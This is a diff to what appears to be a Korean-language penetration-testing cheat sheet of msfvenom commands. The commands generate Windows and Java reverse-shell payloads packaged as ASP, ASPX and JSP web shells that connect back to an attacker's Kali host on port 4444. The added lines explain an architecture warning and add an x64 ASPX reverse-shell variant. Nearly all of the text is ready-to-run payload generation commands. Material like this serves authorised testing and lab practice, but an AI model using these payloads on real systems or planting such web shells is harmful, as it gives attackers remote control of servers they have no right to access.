@@ -68,6 +68,11 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f asp > shell
 
 # ASPX
 msfvenom -p windows/shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f aspx > shell.aspx
+### 트러블 슈팅
+# msfvenom이 No arch selected, selecting arch: x86을 출력했다면 오류가 아니라 32비트 페이로드를 선택했다는 뜻이다
+# 만약 x86 페이로드로 리버스 셸이 연결이 안될 경우 x64로 시도해 볼 수 있다
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f aspx > shell64.aspx
+
 
 # JSP
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f raw > shell.jsp
